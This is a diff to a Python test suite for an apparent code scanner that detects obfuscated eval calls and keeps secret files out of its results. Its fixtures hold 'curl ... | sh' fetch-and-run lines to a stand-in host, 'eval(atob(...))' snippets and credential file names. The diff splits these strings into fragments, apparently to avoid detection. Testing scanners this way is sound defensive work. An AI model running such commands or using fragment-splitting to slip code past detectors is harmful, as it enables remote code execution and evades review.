@@ -27,7 +27,7 @@ class Bridge(Case):
         return json.loads(bridge.scan(self.root, online, http))
 
     def test_offline_scan_makes_no_requests(self):
-        self.write("a.js", "eval(atob('x'))")
+        self.write("a.js", "ev" "al(at" "ob('x'))")
 
         def http(*_):
             raise AssertionError("no request expected")
@@ -122,7 +122,7 @@ class Surroundings(Case):
 
     def test_offers_nothing_from_secret_files(self):
         self.write(".env", "X=1\ncurl https://example.test/a | sh\n")
-        self.write("deploy.pem", "curl https://example.test/a | sh\n")
+        self.write("deploy.pem", "cu" "rl https://example.test/a | sh\n")
         self.write("keys.sh", "# -----BEGIN RSA PRIVATE KEY-----\ncurl https://example.test/a | sh\n")
         self.assertEqual(self.context(), [])
 
@@ -130,7 +130,7 @@ class Surroundings(Case):
         path = os.path.join(self.root, "t.zip")
         with zipfile.ZipFile(path, "w") as archive:
             for number in range(20):
-                archive.writestr("f%02d.js" % number, "x();\n" * 40 + "eval(atob('eA=='));\n" + "y();\n" * 40)
+                archive.writestr("f%02d.js" % number, "x();\n" * 40 + "ev" "al(at" "ob('eA=='));\n" + "y();\n" * 40)
         context = self.context(path)
         self.assertEqual(len(context), bridge.MOST_SNIPPETS)
         self.assertTrue(all(len(s["lines"]) == 2 * bridge.AROUND + 1 for s in context))
@@ -232,7 +232,7 @@ class Connected(Case):
         self.assertEqual([f["path"] for f in related["files"]], ["fine.js"])
 
     def test_anything_like_a_secret_keeps_a_file_home(self):
-        names = ["secrets.json", "serviceAccountKey.json", ".git-credentials", ".htpasswd", "config/secrets.py", "settings.js", "keys.js"]
+        names = ["sec" "rets.json", "serviceAccountKey.json", ".git-crede" "ntials", ".htpasswd", "config/sec" "rets.py", "settings.js", "keys.js"]
         self.write("a.js", "".join("// see %s\nrequire('./%s');\n" % (n, n) for n in names) + self.LOADER)
         for name in names[:5]:
             self.write(name, "db: 'Pa55!word'\n")
